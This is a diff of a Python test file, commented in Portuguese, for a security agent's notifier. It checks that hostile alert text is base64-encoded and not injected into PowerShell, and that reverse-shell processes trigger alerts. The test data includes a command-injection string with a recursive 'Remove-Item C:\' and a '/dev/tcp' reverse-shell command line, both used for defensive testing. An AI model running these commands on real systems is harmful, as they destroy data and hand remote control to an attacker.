@@ -79,16 +79,42 @@ def test_macos_passes_text_as_script_arguments_not_inside_the_script():
     assert cmd[0] in ("osascript", "launchctl")
 
 
-def test_windows_uses_msg_with_single_argument():
+def test_windows_toast_winrt_sem_interpolar_texto_hostil():
+    import base64
     n, rec = make("windows")
-    assert n.notify("ORCS: teste", "oi & calc.exe | dir", key="w")
+    hostile = "oi & calc.exe | dir'; Remove-Item C:\\ -Recurse; '"
+    assert n.notify("ORCS: teste", hostile, key="w")
+    assert len(rec.cmds) == 1                       # toast entregou: msg nem é tentado
     cmd = rec.cmds[0]
-    assert cmd[:3] == ["msg", "*", "/TIME:60"] and len(cmd) == 4 and "calc.exe" in cmd[3]
+    assert cmd[0] == "powershell" and "-EncodedCommand" in cmd
+    assert all("calc.exe" not in a and "Remove-Item" not in a for a in cmd)
+    script = base64.b64decode(cmd[-1]).decode("utf-16-le")
+    assert "ToastNotificationManager" in script and "InnerText" in script
+    assert "calc.exe" not in script and "Remove-Item" not in script   # texto só em base64
+    blobs = [base64.b64decode(s).decode("utf-8")
+             for s in __import__("re").findall(r"FromBase64String\('([A-Za-z0-9+/=]+)'\)", script)]
+    assert blobs == ["ORCS: teste", hostile]
+
+
+def test_windows_msg_e_so_fallback_quando_toast_falha():
+    calls = []
+
+    def runner(cmd):
+        calls.append(list(cmd))
+        return cmd[0] == "msg"                      # toast falha, msg entrega
+
+    n = Notifier(runner=runner, os_name="windows", sync=True, clock=Clock(),
+                 users_provider=lambda: [])
+    assert n.notify("ORCS: teste", "oi & calc.exe | dir", key="w")
+    assert n.delivered is True
+    assert [c[0] for c in calls] == ["powershell", "msg"]
+    assert calls[1][:3] == ["msg", "*", "/TIME:60"] and len(calls[1]) == 4
+    assert "calc.exe" in calls[1][3]                # um argumento só, sem shell
 
 
 def test_rate_limit_per_key_and_per_hour_with_single_summary():
     clk = Clock()
-    n, rec = make("windows", clock=clk, per_key_s=30, max_per_hour=3)
+    n, rec = make("linux", is_root=False, clock=clk, per_key_s=30, max_per_hour=3)
     assert n.notify("a", "x", key="k") and not n.notify("a", "x", key="k")     # mesma chave: espera
     clk.t += 31
     assert n.notify("a", "x", key="k")
@@ -99,9 +125,9 @@ def test_rate_limit_per_key_and_per_hour_with_single_summary():
         clk.t += 31
         n.notify("c", "z", key=f"x{i}")
     assert len(rec.cmds) == sent + 1, "o excedente deve virar UM aviso de resumo"
-    assert "muitos alertas" in rec.cmds[-1][-1]
+    assert "muitos alertas" in rec.cmds[-1][-2]
     clk.t += 3601
-    assert n.notify("d", "w", key="novo") and "muitos alertas" not in rec.cmds[-1][-1]
+    assert n.notify("d", "w", key="novo") and "muitos alertas" not in rec.cmds[-1][-2]
 
 
 def test_disabled_and_empty_title_and_delivery_failure():
@@ -157,11 +183,11 @@ def _restore():
 def test_critical_alert_notifies_once_and_weak_ones_do_not(tmp_path):
     from test_netdefense import est
     try:
-        n, rec = make("windows")
+        n, rec = make("linux", is_root=False)
         ag = agent_with(tmp_path, n, [_proc("bash", 10, [est("203.0.113.9", 4444)]),
                                      _proc("curl", 11, [est("203.0.113.9", 4444)], remote_ports=[4444])])
         ag.scan_once()
-        texts = [c[-1] for c in rec.cmds]
+        texts = [" ".join(c) for c in rec.cmds]
         assert any("alerta crítico" in t and "bash" in t for t in texts), texts
         assert not any("curl" in t for t in texts), "alerta de gravidade 3 não deve notificar"
         before = len(rec.cmds)
@@ -174,16 +200,16 @@ def test_critical_alert_notifies_once_and_weak_ones_do_not(tmp_path):
 def test_network_actions_notify(tmp_path):
     from test_netdefense import est
     try:
-        n, rec = make("windows", per_key_s=0)
+        n, rec = make("linux", is_root=False, per_key_s=0)
         ag = agent_with(tmp_path, n, [_proc("bash", 10, [est("203.0.113.9", 4444)])], auto_isolate=True)
         ag.scan_once()
-        assert any("bloqueada" in c[-1] for c in rec.cmds), rec.cmds
-        n2, rec2 = make("windows", per_key_s=0)
+        assert any("bloqueada" in " ".join(c) for c in rec.cmds), rec.cmds
+        n2, rec2 = make("linux", is_root=False, per_key_s=0)
         ag2 = agent_with(tmp_path / "x", n2, [_proc("bash", 10, [est("203.0.113.9", 4444)],
                                                       cmdline="bash -i >& /dev/tcp/203.0.113.9/4444")],
                          auto_isolate=True)
         ag2.scan_once()
-        assert any("rede isolada" in c[-1] for c in rec2.cmds), rec2.cmds
+        assert any("rede isolada" in " ".join(c) for c in rec2.cmds), rec2.cmds
     finally:
         _restore()
 
